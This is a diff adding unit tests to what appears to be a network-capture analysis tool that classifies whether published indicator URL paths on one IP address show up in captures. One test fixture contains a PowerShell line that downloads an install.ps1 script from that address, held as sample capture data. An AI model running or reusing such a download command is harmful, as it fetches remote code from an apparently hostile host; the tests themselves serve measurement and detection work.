@@ -46,6 +46,49 @@ def names_from(http):
     return names
 
 
+class ThePath(unittest.TestCase):
+    """The path is a separate observable from the host, and its four kinds must not merge.
+
+    Measured 2027-01-02 on the 2026 corpus: of 49 published URLs, 15 are a root path, 10 carry their
+    path as a parsed cleartext request, 1 has it inside another cleartext payload, and 23 have it
+    nowhere in the capture. Before this rule the record said only "the path is not in the capture"
+    for 44 of them, which was true for 23.
+    """
+
+    def record(self, url, raw=b"", requests=()):
+        return measure.url_recall(raw, {"83.141.88.113"}, [url],
+                                  endpoints={"83.141.88.113"}, requests=list(requests))[0]
+
+    def test_a_cleartext_request_carrying_the_path_is_credited(self):
+        r = self.record("http://83.141.88.113:8133/api/t",
+                        requests=[("83.141.88.113", "/api/t")])
+        self.assertEqual(r["path_kind"], "path seen as a request target")
+        self.assertTrue(r["path_in_capture"])
+        self.assertEqual(r["path"], "/api/t")
+
+    def test_a_path_written_inside_a_body_is_credited_with_its_own_kind(self):
+        r = self.record("http://83.141.88.113:8133/install.ps1",
+                        raw=b"powershell -c iwr http://83.141.88.113:8133/install.ps1")
+        self.assertEqual(r["path_kind"], "path seen inside a cleartext body")
+        self.assertTrue(r["path_in_capture"])
+
+    def test_a_root_path_is_the_host_and_nothing_more(self):
+        r = self.record("http://83.141.88.113:8133/")
+        self.assertEqual(r["path_kind"], "root path: the host is the whole observable")
+        self.assertTrue(r["path_in_capture"])
+
+    def test_a_path_the_capture_never_shows_says_so(self):
+        r = self.record("https://83.141.88.113:8133/secret/beacon.js")
+        self.assertEqual(r["path_kind"], "path not in the capture")
+        self.assertFalse(r["path_in_capture"])
+
+    def test_a_path_of_three_characters_is_not_evidence(self):
+        # "/dl" turning up in a capture by accident is not the capture showing the path, so a path
+        # that short is never counted as seen in a body.
+        r = self.record("http://83.141.88.113:8133/dl", raw=b"x/dl/y")
+        self.assertEqual(r["path_kind"], "path not in the capture")
+
+
 class HostWithAPort(unittest.TestCase):
     def test_a_host_header_with_a_port_names_the_address(self):
         names = names_from([{"host": "83.141.88.113:8133", "target": "/api/t", "method": "POST"}])
